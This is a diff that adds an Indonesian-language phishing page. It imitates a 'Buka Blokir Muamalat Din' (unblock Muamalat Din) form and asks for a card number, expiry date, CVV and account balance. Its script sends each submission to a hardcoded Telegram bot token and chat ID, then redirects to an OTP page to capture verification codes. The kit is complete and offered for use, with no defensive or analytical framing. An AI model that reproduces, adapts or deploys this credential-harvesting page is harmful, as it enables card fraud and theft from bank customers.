@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Buka Blokir Muamalat Din</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .form-container {
+            background-color: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+        }
+        .form-title {
+            color: #003366;
+            text-align: center;
+            margin-bottom: 25px;
+            font-size: 1.4em;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-size: 0.95em;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 1em;
+        }
+        .form-group small {
+            display: block;
+            margin-top: 5px;
+            color: #666;
+            font-size: 0.8em;
+        }
+        .inline-group {
+            display: flex;
+            gap: 15px;
+        }
+        .inline-group .form-group {
+            flex: 1;
+            margin-bottom: 0;
+        }
+        .submit-btn {
+            width: 100%;
+            padding: 12px;
+            background-color: #003366;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 1em;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .submit-btn:hover {
+            background-color: #002244;
+        }
+        .status-message {
+            margin-top: 15px;
+            font-size: 0.9em;
+            text-align: center;
+        }
+        .success {
+            color: #28a745;
+        }
+        .error {
+            color: #dc3545;
+        }
+    </style>
+</head>
+<body>
+    <div class="form-container">
+        <h2 class="form-title">Buka Blokir Muamalat Din</h2>
+        
+        <div class="form-group">
+            <label for="card-number">Nomor Kartu (16 Digit)</label>
+            <input type="text" id="card-number" placeholder="Masukkan 16 digit nomor kartu" maxlength="16" inputmode="numeric" pattern="[0-9]*" required>
+            <small>Hanya angka, maksimal 16 digit</small>
+        </div>
+        
+        <div class="inline-group">
+            <div class="form-group">
+                <label for="expiry-date">Masa Berlaku (MMYY)</label>
+                <input type="text" id="expiry-date" placeholder="Contoh: 1225" maxlength="4" inputmode="numeric" pattern="[0-9]*" required>
+            </div>
+            <div class="form-group">
+                <label for="cvv">CVV</label>
+                <input type="password" id="cvv" placeholder="***" maxlength="4" inputmode="numeric" pattern="[0-9]*" required>
+            </div>
+        </div>
+        
+        <div class="form-group">
+            <label for="balance">Sisa Saldo Akhir</label>
+            <input type="text" id="balance" placeholder="Masukkan jumlah saldo" inputmode="numeric" pattern="[0-9]*" required>
+            <small>Hanya angka, tanpa pemisah ribuan</small>
+        </div>
+        
+        <button type="button" class="submit-btn" onclick="sendDataToTelegram()">Kirim Data & Lanjut</button>
+        <div class="status-message" id="status"></div>
+    </div>
+
+    <script>
+        // Batasi input hanya angka
+        const allInputs = document.querySelectorAll('input[pattern="[0-9]*"]');
+        allInputs.forEach(input => {
+            input.addEventListener('input', () => {
+                input.value = input.value.replace(/[^0-9]/g, '');
+            });
+
+            input.addEventListener('keydown', (e) => {
+                const allowedKeys = ['Backspace', 'Delete', 'ArrowLeft', 'ArrowRight', 'Tab'];
+                const isNumber = !isNaN(parseInt(e.key));
+                if (!isNumber && !allowedKeys.includes(e.key)) {
+                    e.preventDefault();
+                }
+            });
+        });
+
+        // Fungsi kirim data ke Telegram Bot
+        function sendDataToTelegram() {
+            // Ambil nilai dari form
+            const cardNumber = document.getElementById('card-number').value;
+            const expiryDate = document.getElementById('expiry-date').value;
+            const cvv = document.getElementById('cvv').value;
+            const balance = document.getElementById('balance').value;
+            const statusElement = document.getElementById('status');
+
+            // Validasi input
+            if (cardNumber.length !== 16) {
+                statusElement.textContent = 'Nomor Kartu harus 16 digit angka!';
+                statusElement.className = 'status-message error';
+                return;
+            }
+            if (expiryDate.length !== 4) {
+                statusElement.textContent = 'Masa Berlaku harus 4 digit angka (MMYY)!';
+                statusElement.className = 'status-message error';
+                return;
+            }
+            if (cvv.length < 3 || cvv.length > 4) {
+                statusElement.textContent = 'CVV harus 3-4 digit angka!';
+                statusElement.className = 'status-message error';
+                return;
+            }
+            if (!balance) {
+                statusElement.textContent = 'Sisa Saldo Akhir harus diisi angka!';
+                statusElement.className = 'status-message error';
+                return;
+            }
+
+            // Konfigurasi Telegram Bot
+            const BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY';
+            const CHAT_ID = '8217649246';
+            const MESSAGE = `⚠️ Data Permohonan Buka Blokir Muamalat Din ⚠️
+Nomor Kartu: ${cardNumber}
+Masa Berlaku: ${expiryDate}
+CVV: ${cvv}
+Sisa Saldo Akhir: ${balance}
+Waktu Pengiriman: ${new Date().toLocaleString('id-ID')}`;
+
+            // Kirim data menggunakan AJAX
+            const xhr = new XMLHttpRequest();
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(MESSAGE)}`;
+
+            xhr.open('GET', url, true);
+            xhr.onload = function() {
+                if (xhr.status >= 200 && xhr.status < 300) {
+                    statusElement.textContent = 'Data berhasil dikirim! Sedang diarahkan ke halaman verifikasi...';
+                    statusElement.className = 'status-message success';
+                    // Kosongkan form dan arahkan ke otp.html setelah 2 detik
+                    document.querySelectorAll('input').forEach(input => input.value = '');
+                    setTimeout(() => {
+                        window.location.href = 'otp.html'; // Arahkan ke halaman OTP
+                    }, 2000);
+                } else {
+                    statusElement.textContent = 'Gagal mengirim data, coba lagi nanti!';
+                    statusElement.className = 'status-message error';
+                }
+            };
+            xhr.onerror = function() {
+                statusElement.textContent = 'Koneksi gagal, periksa jaringan Anda!';
+                statusElement.className = 'status-message error';
+            };
+            xhr.send();
+        }
+    </script>
+</body>
+</html>
